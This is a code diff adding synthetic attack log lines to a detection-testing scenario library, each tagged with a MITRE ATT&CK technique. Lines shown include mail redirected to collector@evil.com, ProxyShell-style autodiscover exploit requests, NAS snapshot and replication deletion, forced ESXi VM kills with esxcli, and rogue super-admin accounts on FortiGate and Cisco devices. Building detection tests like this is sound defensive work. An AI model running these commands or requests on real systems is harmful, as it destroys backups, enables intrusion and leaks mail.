@@ -1913,4 +1913,18 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1114.003", desc: "\u2026and an existing rule repointed, which leaves no new rule to notice", line: "{\"CreationTime\": \"2026-09-22T09:20:00\", \"Operation\": \"Set-TransportRule\", \"UserId\": \"attacker@corp.com\", \"Workload\": \"Exchange\", \"Parameters\": [{\"Name\": \"Identity\", \"Value\": \"Journal\"}, {\"Name\": \"RedirectMessageTo\", \"Value\": \"collector@evil.com\"}], \"ClientIP\": \"203.0.113.7\"}" },
   { technique: "T1190", desc: "ProxyShell path confusion routing autodiscover to the PowerShell backend", line: "<13>Sep 22 09:20:05 EXCH01 IIS: 2026-09-22 09:20:05 10.0.0.5 POST /autodiscover/autodiscover.json?@evil.com/powershell/?&Email=autodiscover/autodiscover.json%3f@evil.com 443 - 203.0.113.9 Mozilla/5.0 200" },
   { technique: "T1190", desc: "ProxyNotShell autodiscover payload in the Email parameter", line: "<13>Sep 22 09:20:06 EXCH01 IIS: 2026-09-22 09:20:06 10.0.0.5 POST /autodiscover/autodiscover.json &Email=autodiscover/autodiscover.json%3F@evil.com 443 - 203.0.113.9 Mozilla/5.0 200" },
+
+  // The NAS that holds the only copy, the hypervisor that holds every server,
+  // and the firewall that fronts both. `Backup Schedule Modification` waited
+  // for a log to say "unauthorized"; nothing in the library read a forced VM
+  // kill without an "all"/"every" qualifier on the same line; and admin
+  // CREATION on a network device was absent while admin login failure was not.
+  { technique: "T1490", desc: "NAS snapshot schedule disabled on the share holding the backups", line: "<134>Sep 23 09:20:01 nas01 Snapshot: Snapshot schedule [daily-prod] of shared folder [finance] was disabled by user [admin] from [203.0.113.7]" },
+  { technique: "T1490", desc: "\u2026offsite replication task deleted, so nothing leaves the box either", line: "<134>Sep 23 09:20:02 nas01 SnapshotReplicate: Replication task [offsite-prod] was deleted by user [admin] from [203.0.113.7]" },
+  { technique: "T1490", desc: "\u2026and snapshot retention wound down to zero days, which deletes what is already there", line: "<134>Sep 23 09:20:03 nas01 Snapshot: Snapshot retention policy for shared folder [finance] changed: keep 30 days set to 0 days by user [admin]" },
+  { technique: "T1489", desc: "ESXi VM SIGKILLed with --type=force, the step before the .vmdk files are encrypted", line: "<134>Sep 23 09:21:01 esxi01 shell[2098311]: esxcli vm process kill --type=force --world-id=2098311" },
+  { technique: "T1489", desc: "\u2026the short flag form the published ESXi ransomware scripts use", line: "<134>Sep 23 09:21:02 esxi01 shell[2098312]: esxcli vm process kill -t force -w 2098315" },
+  { technique: "T1489", desc: "\u2026and Proxmox pulling the plug on a guest with a qmstop task rather than qmshutdown", line: "<134>Sep 23 09:21:03 pve01 pvedaemon[1580]: <root@pam> starting task UPID:pve01:00001A2B:0000FFEE:68BC1234:qmstop:101:root@pam:" },
+  { technique: "T1136.001", desc: "FortiGate administrator added with a super_admin profile", line: "<189>date=2026-09-23 time=09:22:01 devname=\"FG100F\" devid=\"FG100FTK20001234\" logid=\"0100044547\" type=\"event\" subtype=\"system\" level=\"information\" vd=\"root\" logdesc=\"Object attribute configured\" user=\"admin\" ui=\"GUI(203.0.113.7)\" action=\"Add\" cfgtid=1912766 cfgpath=\"system.admin\" cfgobj=\"svcacct\" cfgattr=\"accprofile[super_admin]\" msg=\"Add system.admin svcacct\"" },
+  { technique: "T1136.001", desc: "\u2026and a Cisco IOS username written straight in at privilege 15", line: "<134>Sep 23 09:22:04 rtr-core01 %SYS-5-CONFIG_I: Configured from console by admin on vty0: username svcacct privilege 15 secret 5 $1$abcd$efghijklmnop" },
 ];
